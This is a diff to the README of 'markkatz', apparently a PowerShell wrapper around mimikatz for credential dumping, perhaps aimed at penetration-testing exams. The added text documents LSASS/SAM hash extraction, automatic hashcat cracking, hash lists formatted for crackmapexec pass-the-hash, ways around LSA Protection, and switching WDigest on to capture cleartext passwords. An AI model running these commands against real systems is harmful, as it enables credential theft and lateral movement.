@@ -21,6 +21,9 @@ powershell -ep bypass -f markkatz.ps1 -Auto -Module all
 
 # One module, custom mimikatz path, save parsed results
 powershell -ep bypass -f markkatz.ps1 -Module lsass -MimikatzPath C:\Tools\mimikatz\x64\mimikatz.exe -Json out.json
+
+# Also auto-crack recovered NTLM hashes with hashcat, fold cracked passwords into the summary
+powershell -ep bypass -f markkatz.ps1 -Auto -Wordlist rockyou.txt
 ```
 
 If `-MimikatzPath` is omitted, markkatz looks for `mimikatz.exe` next to the
@@ -37,6 +40,35 @@ script, then on `PATH`.
 | `-Json <path>` | Write parsed results (not raw mimikatz text) to a JSON file |
 | `-Exam` | Trim low-signal output (hides SHA1 lines) |
 | `-NoColor` | Disable ANSI colour |
+| `-HashFile <path>` | Where to write recovered NTLM hashes (default `markkatz_hashes.txt` in cwd) |
+| `-Wordlist <path>` | If hashcat is on `PATH`, auto-crack recovered hashes against this wordlist and show cracked passwords in the summary |
+| `-SkipChecks` | Skip the LSA Protection / Credential Guard / WDigest pre-checks |
+
+## Pre-run environment checks
+
+Before touching mimikatz, markkatz checks three things that otherwise produce
+a confusing **zero-hit result that looks identical to "no creds cached":**
+
+| Check | Registry / API | If enabled |
+|-------|-----------------|------------|
+| LSA Protection (RunAsPPL) | `HKLM:\SYSTEM\CurrentControlSet\Control\Lsa\RunAsPPL` | sekurlsa can't open `lsass.exe` at all — needs mimikatz's signed driver (`!+` / `!processprotect`) or an offline `comsvcs.dll` minidump |
+| Credential Guard | `LsaCfgFlags` / `Win32_DeviceGuard.SecurityServicesRunning` | LSASS secrets live in an isolated VBS container — **no mimikatz bypass exists**; look at DPAPI, files/registry, or Kerberos tickets instead |
+| WDigest UseLogonCredential | `HKLM:\...\SecurityProviders\WDigest\UseLogonCredential` | If off (default since Win10/2012R2), cleartext won't show up even with a live session. If elevated and interactive, markkatz offers to flip it on for **future** logons |
+
+Skip this pass with `-SkipChecks` if you already know the target's posture.
+
+## Hash export + auto-crack
+
+Any run that recovers NTLM hashes (LSASS or SAM) writes two files alongside
+the JSON output:
+
+- `markkatz_hashes.txt` — `user:ntlm`, ready for `hashcat -m 1000`
+- `markkatz_hashes.pth.txt` — bare hash list, ready to paste into
+  `crackmapexec smb <targets> -H (Get-Content markkatz_hashes.pth.txt)`
+
+Pass `-Wordlist <path>` and, if `hashcat.exe` is on `PATH`, markkatz runs
+`hashcat -m 1000` against the recovered hashes automatically and shows any
+cracked cleartext password inline in the summary next to that hash.
 
 ## What each module pulls
 
